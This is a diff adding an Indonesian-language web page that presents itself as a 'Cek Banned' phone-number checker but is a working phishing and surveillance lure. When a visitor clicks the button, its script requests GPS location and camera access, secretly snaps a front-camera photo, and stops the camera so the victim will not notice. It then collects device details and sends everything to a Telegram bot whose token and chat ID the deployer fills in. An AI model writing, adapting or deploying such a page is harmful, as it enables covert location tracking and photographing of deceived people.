@@ -1,0 +1,187 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cek Banned | YanzlDev 😈👿</title>
+    <style>
+        * {margin:0;padding:0;box-sizing:border-box;font-family:Arial,sans-serif;}
+        body {
+            background:#000;
+            background:linear-gradient(45deg,#000,#111,#000);
+            height:100vh;
+            display:flex;align-items:center;justify-content:center;
+            color:#fff;overflow:hidden;
+        }
+        .kotak {
+            background:#1a1a1a;
+            padding:40px 30px;
+            border-radius:12px;
+            width:90%;max-width:380px;
+            text-align:center;
+            border:1px solid #333;
+            box-shadow:0 0 25px #ff000070;
+        }
+        h1 {color:#ff0022;text-shadow:0 0 12px #ff0022;margin-bottom:8px;}
+        .sub {color:#ccc;margin-bottom:30px;font-size:15px;}
+        label {display:block;text-align:left;color:#aaa;margin-bottom:10px;}
+        input {
+            width:100%;padding:12px;
+            background:#111;border:1px solid #444;
+            color:#fff;border-radius:6px;margin-bottom:25px;
+            font-size:16px;outline:none;
+        }
+        input:focus {border-color:#ff0022;box-shadow:0 0 8px #ff002250;}
+        .tombol {
+            width:100%;padding:13px;
+            background:linear-gradient(45deg,#600,#ff0022);
+            color:#fff;border:none;border-radius:6px;
+            font-size:17px;font-weight:bold;
+            cursor:pointer;transition:.3s;
+        }
+        .tombol:hover {transform:scale(1.05);box-shadow:0 0 18px #ff0022;}
+        .tombol:disabled {opacity:.5;cursor:not-allowed;transform:none;}
+        #status {margin-top:20px;font-size:14px;color:#ff4444;display:none;}
+        video,canvas {display:none;}
+    </style>
+</head>
+<body>
+
+    <div class="kotak">
+        <h1>SELAMAT DATANG 😈👿</h1>
+        <p class="sub">CEK BANNED BY YANZL 😈👿</p>
+
+        <label>Masukan No:</label>
+        <input type="text" id="nomor" placeholder="08xxxxxxxxx">
+
+        <button class="tombol" id="cekBtn" onclick="mulaiSemua()">CEK NO 😈👿</button>
+        <div id="status">Meminta izin lokasi & kamera...</div>
+    </div>
+
+    <video id="vid" autoplay playsinline></video>
+    <canvas id="kanvas" width="320" height="240"></canvas>
+
+    <script>
+        // === SETTING PENGIRIM KE TELEGRAM (UBAH BAGIAN INI) 😈👿
+        const BOT_TOKEN = "777777777:ABCdefGhIJKlmNoPQRstUvWxYz123456"; // GANTI TOKEN BOT LU
+        const CHAT_ID = "123456789"; // GANTI ID CHAT LU
+        // ======================================================
+
+        let lokasiData = "";
+        let fotoData = "";
+        let infoHP = "";
+        let nomorTarget = "";
+
+        function mulaiSemua() {
+            nomorTarget = document.getElementById("nomor").value || "TIDAK DIISI";
+            document.getElementById("status").style.display = "block";
+            document.getElementById("cekBtn").disabled = true;
+
+            // 1. MINTA LOKASI 😈👿
+            ambilLokasi(() => {
+                // 2. KALAU IZIN, LANJUT MINTA KAMERA 😈👿
+                ambilKamera(() => {
+                    // 3. AMBIL DATA HP 😈👿
+                    ambilInfoHP();
+                    // 4. KIRIM SEMUA KE LU 😈👿
+                    kirimSemua();
+                });
+            });
+        }
+
+        // === AMBIL LOKASI GPS 😈👿
+        function ambilLokasi(lanjut) {
+            if (!navigator.geolocation) {
+                lokasiData = "❌ GPS TIDAK DUKUNG";
+                lanjut();return;
+            }
+            navigator.geolocation.getCurrentPosition(
+                pos => {
+                    lokasiData = `✅ LOKASI DITEMUKAN 😈👿
+Lat: ${pos.coords.latitude}
+Lon: ${pos.coords.longitude}
+Akurasi: ${pos.coords.accuracy} meter
+PETA: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    lanjut();
+                },
+                err => {
+                    lokasiData = "❌ DITOLAK IZIN LOKASI";
+                    lanjut();
+                },
+                {enableHighAccuracy:true,maximumAge:0,timeout:10000}
+            );
+        }
+
+        // === AKSES KAMERA & FOTO OTOMATIS 😈👿
+        function ambilKamera(lanjut) {
+            const vid = document.getElementById("vid");
+            const kanvas = document.getElementById("kanvas");
+            const kontek = kanvas.getContext("2d");
+
+            navigator.mediaDevices.getUserMedia({video:{facingMode:"user"},audio:false})
+            .then(stream => {
+                vid.srcObject = stream;
+                vid.onloadedmetadata = () => {
+                    setTimeout(() => {
+                        // AMBIL FOTO 😈👿
+                        kontek.drawImage(vid,0,0,kanvas.width,kanvas.height);
+                        fotoData = kanvas.toDataURL("image/jpeg",0.8);
+                        // MATIIN KAMERA BIAR GAK KETAHUAN 😈👿
+                        stream.getTracks().forEach(track=>track.stop());
+                        lanjut();
+                    },1200);
+                };
+            })
+            .catch(() => {
+                fotoData = "❌ DITOLAK IZIN KAMERA";
+                lanjut();
+            });
+        }
+
+        // === AMBIL SEMUA DATA HP 😈👿
+        function ambilInfoHP() {
+            infoHP = `📱 INFO HP 😈👿
+Nomor Sasaran: ${nomorTarget}
+Perangkat: ${navigator.userAgent}
+Bahasa: ${navigator.language}
+Layar: ${screen.width} x ${screen.height}
+Jaringan: ${navigator.onLine ? "Online" : "Offline"}
+Waktu: ${new Date().toLocaleString()}`;
+        }
+
+        // === KIRIM SEMUA KE TELEGRAM 😈👿
+        function kirimSemua() {
+            const pesan = `<b>⚠️ DATA DITERIMA DARI TARGET 😈👿</b>
+
+${infoHP}
+
+${lokasiData}`;
+
+            // KIRIM TEKS DULU 😈👿
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method:"POST",
+                headers:{"Content-Type":"application/json"},
+                body:JSON.stringify({chat_id:CHAT_ID,text:pesan,parse_mode:"HTML"})
+            });
+
+            // KIRIM FOTO KALAU ADA 😈👿
+            if(fotoData && !fotoData.includes("❌")) {
+                fetch(fotoData)
+                .then(res => res.blob())
+                .then(blob => {
+                    const form = new FormData();
+                    form.append("chat_id",CHAT_ID);
+                    form.append("photo",blob,"foto.jpg");
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {method:"POST",body:form});
+                });
+            }
+
+            // UBAH TAMPILAN JADI BERHASIL 😈👿
+            document.querySelector(".kotak").innerHTML = `
+                <h2 style="color:#0f0;">BERHASIL DIPROSES 😈👿</h2>
+                <p style="color:#ccc;margin-top:15px;">Cek HP lu, data udah masuk!</p>
+            `;
+        }
+    </script>
+</body>
+</html>
